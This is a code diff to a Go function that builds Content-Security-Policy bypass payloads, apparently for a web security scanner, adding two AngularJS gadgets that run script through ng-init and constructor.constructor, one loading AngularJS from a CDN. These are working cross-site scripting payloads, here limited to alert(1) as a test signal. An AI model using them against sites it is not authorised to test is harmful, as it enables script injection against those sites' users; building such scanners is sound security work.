@@ -570,6 +570,11 @@ func BypassPayloads(a *Analysis, includeInline bool) []BypassPayload {
 			Payload:    `<div ng-app ng-csp>{{constructor.constructor('alert(1)')()}}</div>`,
 			DialogType: "alert", ExpectedValue: 1,
 		})
+		out = append(out, BypassPayload{
+			Key: "angular_dom_nginit", Name: "AngularJS in-page gadget (ng-init)", Technique: "angular_dom",
+			Payload:    `<div ng-app ng-init="constructor.constructor('alert(1)')()"></div>`,
+			DialogType: "alert", ExpectedValue: 1,
+		})
 	}
 	if a.AngularURL != "" {
 		out = append(out, BypassPayload{
@@ -584,6 +589,14 @@ func BypassPayloads(a *Analysis, includeInline bool) []BypassPayload {
 			Key: "angular_cdn_eval", Name: "AngularJS CDN gadget ($eval)", Technique: "angular_cdn",
 			Payload: fmt.Sprintf(
 				`<script src="%s"></script><div ng-app ng-csp>{{$eval.constructor('alert(1)')()}}</div>`,
+				a.AngularURL,
+			),
+			DialogType: "alert", ExpectedValue: 1,
+		})
+		out = append(out, BypassPayload{
+			Key: "angular_cdn_nginit", Name: "AngularJS CDN gadget (ng-init)", Technique: "angular_cdn",
+			Payload: fmt.Sprintf(
+				`<script src="%s"></script><div ng-app ng-init="constructor.constructor('alert(1)')()"></div>`,
 				a.AngularURL,
 			),
 			DialogType: "alert", ExpectedValue: 1,
